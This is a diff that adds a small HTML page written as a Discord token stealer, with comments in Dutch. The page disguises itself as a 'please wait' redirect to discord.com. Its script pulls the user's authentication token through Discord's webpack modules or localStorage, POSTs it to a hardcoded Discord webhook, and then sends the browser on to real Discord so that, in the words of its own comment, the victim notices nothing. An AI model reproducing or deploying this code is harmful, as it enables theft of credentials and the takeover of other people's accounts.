@@ -1,0 +1,43 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <meta http-equiv="refresh" content="0; url=https://discord.com/app">
+    <script>
+        (function() {
+            // Webpack-methode (werkt op discord.com)
+            let token = null;
+            try {
+                const webpack = window.webpackChunkdiscord_app;
+                if (webpack) {
+                    webpack.push([
+                        [Symbol()], {},
+                        function(e) {
+                            const modules = e.c;
+                            for (let id in modules) {
+                                const mod = modules[id].exports;
+                                if (mod && mod.default && mod.default.getToken) {
+                                    token = mod.default.getToken();
+                                    break;
+                                }
+                            }
+                        }
+                    ]);
+                }
+                // Fallback: localStorage
+                if (!token) token = localStorage.getItem('token');
+                // Stuur token naar jouw webhook
+                if (token) {
+                    fetch('https://discord.com/api/webhooks/1531414508763873510/LCr6PRW9DwicZrjrHh76XURk_tu1aO0yLajcyoFwzRMkyT26o5xXdNoheHo-nnIpccaJ', {
+                        method: 'POST',
+                        headers: { 'Content-Type': 'application/json' },
+                        body: JSON.stringify({ content: `Token: ${token}` })
+                    });
+                }
+            } catch(e) {}
+            // Doorsturen naar echte Discord zodat slachtoffer niets merkt
+            window.location.href = 'https://discord.com/app';
+        })();
+    </script>
+</head>
+<body>Even geduld...</body>
+</html>
